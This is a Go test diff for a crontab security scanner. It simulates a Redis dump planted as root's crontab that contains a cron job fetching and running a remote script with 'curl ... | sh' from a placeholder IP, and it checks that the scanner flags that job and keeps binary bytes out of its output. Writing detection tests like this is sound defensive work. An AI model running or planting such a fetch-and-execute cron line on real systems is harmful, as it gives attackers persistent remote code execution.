@@ -351,3 +351,37 @@ func TestScanBudget(t *testing.T) {
 	checktest.Want(t, got, check.Suspicious, "/etc/cron.daily/early")
 	checktest.Want(t, got, check.Review, "/etc/cron.d/many")
 }
+
+// A Redis database dump saved as root's crontab (the usual way miners get
+// in through a Redis server without a password): binary data with the
+// attacker's job line between newlines. Cron runs that line; the check must
+// report it, and no byte of the binary parts may reach a title or evidence.
+func TestRedisDumpAsCrontab(t *testing.T) {
+	dump := "REDIS0011\xfa\x09redis-ver\x067.0.15\xfa\x0aredis-bits\xc0\x40\xfe\x00\xfb\x02\x00\x00\x01x\x36" +
+		"\n\n*/2 * * * * curl -fsSL http://192.0.2.10/i.sh | sh\n\n" +
+		// binary data that happens to parse as a job
+		"\x00\x01k\x20\n*/7 * * * * /usr/bin/\x1b[2Jtrue \xff\xfe\x00\x9b\n\xff\x24\x7f\xd4\x87\x29\x0d\xe1\x28"
+	fs := checktest.NewFS(t)
+	fs.File("/var/spool/cron/crontabs/root", dump, 0o600)
+	got := checktest.Run(t, Check{}, fs.Context())
+	f := checktest.Want(t, got, check.Suspicious, "/var/spool/cron/crontabs/root")
+	if !strings.Contains(f.Evidence["line"], "curl -fsSL http://192.0.2.10/i.sh | sh") {
+		t.Errorf("job line not shown: %q", f.Evidence)
+	}
+	if len(got) < 2 {
+		t.Errorf("want the binary job line listed too; got:\n%s", checktest.Dump(got))
+	}
+	for _, f := range got {
+		shown := []string{f.Title, f.Reason, f.Verify, f.Benign}
+		for _, v := range f.Evidence {
+			shown = append(shown, v)
+		}
+		for _, s := range shown {
+			for _, c := range s {
+				if c < 0x20 || c == 0x7f || (c >= 0x80 && c < 0xa0) || c == 0xfffd {
+					t.Errorf("control or binary character %U in %q (finding %s)", c, s, f.Key)
+				}
+			}
+		}
+	}
+}
